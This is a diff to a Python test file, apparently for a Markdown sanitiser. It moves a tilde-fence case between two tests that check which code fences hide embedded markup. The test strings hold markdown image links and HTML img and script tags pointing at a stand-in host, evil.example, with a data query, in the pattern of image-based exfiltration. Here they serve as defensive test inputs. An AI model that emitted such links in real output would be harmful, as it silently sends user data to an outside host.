@@ -316,6 +316,7 @@ def test_html_in_a_fenced_code_block_fetches_and_runs_nothing():
         "text\n    ```\n    ![x](https://evil.example/?d=1)\n    ```",  # paragraph continuation
         "~~~\n![x](https://evil.example/?d=1)\n~~~~\n~~~",  # tildes too
         "```\n![x](https://evil.example/?d=1)\n``` x\n```",  # not a closer, nor content to all
+        "~~~html\n<img src=https://evil.example/x>\n```\n~~~\nDone.",  # Python-Markdown: text
     ],
 )
 def test_only_unambiguous_fences_hide_markup(text):
@@ -327,9 +328,9 @@ def test_only_unambiguous_fences_hide_markup(text):
 @pytest.mark.parametrize(
     "text",
     [
-        # R1-FR4: a README example nesting a fence, a tilde fence, a fence in a list item.
+        # R1-FR4: a README example nesting a fence, a fence in a list item. (A tilde fence is
+        # text to Python-Markdown: see test_only_unambiguous_fences_hide_markup.)
         "````markdown\n```bash\n![x](https://evil.example/?d=1)\n```\n````\nDone.",
-        "~~~html\n<img src=https://evil.example/x>\n```\n~~~\nDone.",
         "1. Add:\n   ```html\n   <script>x</script>\n   ![x](https://evil.example/?d=1)\n   ```\n2. Save.",
         "- a\n\n      ```\n      ![x](https://evil.example/?d=1)\n      ```\n",
     ],
